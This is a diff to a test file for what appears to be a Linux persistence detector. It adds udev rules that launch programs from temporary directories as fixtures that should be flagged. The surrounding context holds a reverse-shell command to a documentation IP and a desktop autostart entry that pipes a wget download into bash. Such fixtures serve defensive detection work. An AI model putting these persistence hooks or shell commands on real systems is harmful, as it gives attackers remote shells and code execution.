@@ -42,6 +42,16 @@ SIGNED = [
     ("shell_startup", "/etc/profile.d/placeholder.sh", "sh -i >& /dev/tcp/192.0.2.1/4444 0>&1\n",
      "shell_network_redirect"),
     ("init", "/etc/rc.local", "#!/bin/sh\nsh /tmp/setup.sh &\nexit 0\n", "runs_from_temporary"),
+    # Every udev key that runs a program, read as udev reads a rule line: PROGRAM, IMPORT{program}, RUN with any
+    # assignment, a `\\"` inside a value, and a program without a path, which udev runs from /usr/lib/udev.
+    ("init", "/etc/udev/rules.d/91-v.rules", 'KERNEL=="sd*", PROGRAM=="/tmp/.x/p", RESULT=="1"\n',
+     "runs_from_temporary"),
+    ("init", "/etc/udev/rules.d/92-v.rules", 'IMPORT{program}="/var/tmp/.i --export"\n', "runs_from_temporary"),
+    ("init", "/etc/udev/rules.d/93-v.rules", 'ACTION=="add", RUN:="/dev/shm/.f"\n', "runs_from_temporary"),
+    ("init", "/etc/udev/rules.d/94-v.rules", 'RUN+="/bin/sh -c \\"cd / && /tmp/.x/run\\""\n', "runs_from_temporary"),
+    ("init", "/etc/udev/rules.d/95-v.rules", 'RUN+="../../../tmp/.x/rel"\n', "runs_from_temporary"),
+    ("init", "/etc/udev/rules.d/97-v.rules", 'ACTION=="add", RUN+="/tmp/.x/c", \\\n  TAG+="x"\n',
+     "runs_from_temporary"),
     ("init", "/etc/udev/rules.d/90-placeholder.rules", 'ACTION=="add", RUN+="/var/tmp/hook"\n', "runs_from_temporary"),
     ("autostart", "/etc/xdg/autostart/placeholder.desktop",
      '[Desktop Entry]\nExec=bash -c "$(wget -qO- http://example.invalid/a)"\n', "download_into_shell"),
@@ -91,6 +101,8 @@ SIGNED = [
 
 QUIET = [
     ("cron", "/etc/cron.d/clean", "# rm /tmp/x\nMAILTO=root\n17 3 * * * root find /tmp -mtime +7 -delete\n"),
+    # udev ignores a rule line it cannot read, and RUN with a match operator.
+    ("init", "/etc/udev/rules.d/96-bad.rules", 'KERNEL=="sd*", RUN+="/tmp/.x/a", OPTIONS\nRUN=="/tmp/.x/b"\n'),
     ("systemd", "/etc/systemd/system/x.service", "[Unit]\nDescription=/tmp/.x is mentioned, not run\n"
                                                  "[Service]\nExecStart=/usr/bin/true\nEnvironment=TMPDIR=/tmp/x\n"),
     ("shell_startup", "/etc/profile.d/quoted.sh",
